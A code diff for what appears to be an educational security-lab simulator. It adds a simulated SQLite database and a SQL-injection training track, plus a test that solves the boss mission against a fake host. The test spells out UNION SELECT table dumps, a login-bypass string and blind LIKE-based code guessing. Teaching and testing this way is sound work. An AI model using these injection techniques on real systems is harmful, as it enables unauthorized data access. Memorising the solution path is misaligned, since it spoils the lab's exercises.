@@ -3,7 +3,7 @@
 //! 미션에는 실행할 코드가 없고, 채점은 `core-lab-engine`의 `Check`만 쓴다 (ADR 0004).
 use crate::{ContentError, FILES, check_id, check_text, err, load, yaml};
 use core_lab_engine::{
-    Check, FileDef, GoalDef, GroupDef, LabDef, LabSession, Limits, RouteDef, UserDef,
+    Check, FileDef, GoalDef, GroupDef, LabDef, LabSession, Limits, RouteDef, SqliteDef, UserDef,
 };
 use serde::{Deserialize, Serialize};
 use std::collections::HashSet;
@@ -49,6 +49,9 @@ pub struct Mission {
     /// 흉내 낸 웹 서버의 응답표 (Web 트랙).
     #[serde(default)]
     http: Vec<RouteDef>,
+    /// 흉내 낸 `sqlite3`의 DB (SQL 트랙).
+    #[serde(default)]
+    sqlite: Option<SqliteDef>,
     pub goals: Vec<MissionGoal>,
     #[serde(default)]
     mistakes: Vec<Mistake>,
@@ -156,6 +159,7 @@ impl Mission {
             hints: Vec::new(),
             web: None,
             http: self.http.clone(),
+            sqlite: self.sqlite.clone(),
         }
     }
 
@@ -476,7 +480,6 @@ cards: [{ id: card, title: 카드, body: 본문, command: ls, figure: [{ text: l
         let tracks = bundled_tracks().unwrap();
         let ids: Vec<_> = tracks.iter().map(|t| t.id.as_str()).collect();
         assert_eq!(ids, ["terminal", "logs", "web", "sqli"]);
-        assert!(tracks[3].missions.is_empty());
         let terminal = &tracks[0].missions;
         assert_eq!(terminal.len(), 8);
         let (boss, stages) = terminal.split_last().unwrap();
@@ -514,6 +517,17 @@ cards: [{ id: card, title: 카드, body: 본문, command: ls, figure: [{ text: l
             .chain(web_boss.fail_lines.clone())
             .collect();
         assert_eq!(lines.len(), 65, "실패 멘트는 겹치지 않아야 한다");
+        let sql = &tracks[3].missions;
+        assert_eq!(sql.len(), 8);
+        let (sql_boss, sql_stages) = sql.split_last().unwrap();
+        assert!(sql_stages.iter().all(|m| !m.placement));
+        assert_eq!(sql_boss.id, "sql-sqhood");
+        assert_eq!(sql_boss.fail_lines.len(), 5);
+        let lines: HashSet<_> = lines
+            .into_iter()
+            .chain(sql_boss.fail_lines.clone())
+            .collect();
+        assert_eq!(lines.len(), 70, "실패 멘트는 겹치지 않아야 한다");
         assert!(
             terminal
                 .iter()
@@ -529,7 +543,7 @@ cards: [{ id: card, title: 카드, body: 본문, command: ls, figure: [{ text: l
             .flat_map(|t| &t.missions)
             .flat_map(|m| &m.cards)
             .collect();
-        assert_eq!(cards.len(), 29);
+        assert_eq!(cards.len(), 39);
         assert!(cards.iter().all(|c| c.figure.len() >= 2));
     }
 
@@ -712,6 +726,57 @@ cards: [{ id: card, title: 카드, body: 본문, command: ls, figure: [{ text: l
         }
     }
 
+    #[test]
+    fn sqhood_can_be_solved_and_the_current_payout_is_a_decoy() {
+        let tracks = bundled_tracks().unwrap();
+        let boss = tracks[3].missions.last().unwrap();
+        let mut s = session(boss);
+        assert!(s.goals_now().iter().all(|g| !g));
+        let item = |q: &str| format!("curl \"sqhood.lab/item?id={q}\"");
+        assert!(s.run(&item("13")).text.contains("그런 매물은 없습니다"));
+        let now = s.run(&item("0 UNION SELECT item_id, account FROM payouts --"));
+        assert!(now.text.contains("심사 중") && !now.text.contains("666-13"));
+        // 괄호를 닫지 않은 우회와 쿠키 없는 금고는 막힌다.
+        assert!(
+            s.run(r#"curl -d "id=' OR role = 'cashier' --&pw=x" sqhood.lab/staff/login"#)
+                .text
+                .contains("Internal Server Error")
+        );
+        assert!(
+            s.run("curl -d code=631 sqhood.lab/vault/open")
+                .text
+                .contains("열리지 않습니다")
+        );
+        for line in [
+            "cat case/letter.txt case/error.log".to_string(),
+            item("13 --"),
+            "echo 할머니의 자개장 > report/item.txt".into(),
+            item("0 UNION SELECT name, sql FROM sqlite_master --"),
+            "echo payouts_old > report/table.txt".into(),
+            item("0 UNION SELECT item_id, account FROM payouts_old --"),
+            "echo 666-13-90210 > report/account.txt".into(),
+            r#"curl -d "id=') OR role = 'cashier' AND active = '1' --&pw=x" sqhood.lab/staff/login > report/desk.txt"#.into(),
+            r#"curl -b desk=7c1e "sqhood.lab/vault/check?owner=sqhood' AND code LIKE '6%""#.into(),
+            r#"curl -b desk=7c1e "sqhood.lab/vault/check?owner=sqhood' AND code = '631""#.into(),
+            "echo 631 > report/code.txt".into(),
+            "curl -b desk=7c1e -d code=631 sqhood.lab/vault/open > report/vault.txt".into(),
+            "chmod 600 report/code.txt".into(),
+        ] {
+            assert!(!s.run(&line).failed, "{line}");
+            assert!(boss.kept_texts().all(|t| s.holds_text(t)), "{line}");
+        }
+        assert_eq!(s.goals_now(), [true; 7]);
+        for line in [
+            "rm case/letter.txt",
+            "echo x > case/error.log",
+            "rm -r case",
+        ] {
+            let mut s = session(boss);
+            s.run(line);
+            assert!(!boss.kept_texts().all(|t| s.holds_text(t)), "{line}");
+        }
+    }
+
     /// 흔한 실수로 정한 입력은 새 환경에서 어떤 목표도 달성하지 않는다.
     #[test]
     fn bundled_mistakes_do_not_complete_goals() {
@@ -739,7 +804,12 @@ cards: [{ id: card, title: 카드, body: 본문, command: ls, figure: [{ text: l
     fn lesson_examples_match_the_simulator() {
         let courses = crate::bundled().unwrap();
         let tracks = bundled_tracks().unwrap();
-        for (course, track) in [("linux-terminal", 0), ("log-reading", 1), ("web-basics", 2)] {
+        for (course, track) in [
+            ("linux-terminal", 0),
+            ("log-reading", 1),
+            ("web-basics", 2),
+            ("sql-injection", 3),
+        ] {
             let course = courses.iter().find(|c| c.id == course).unwrap();
             for lesson in &course.lessons {
                 let linked: Vec<_> = tracks[track]
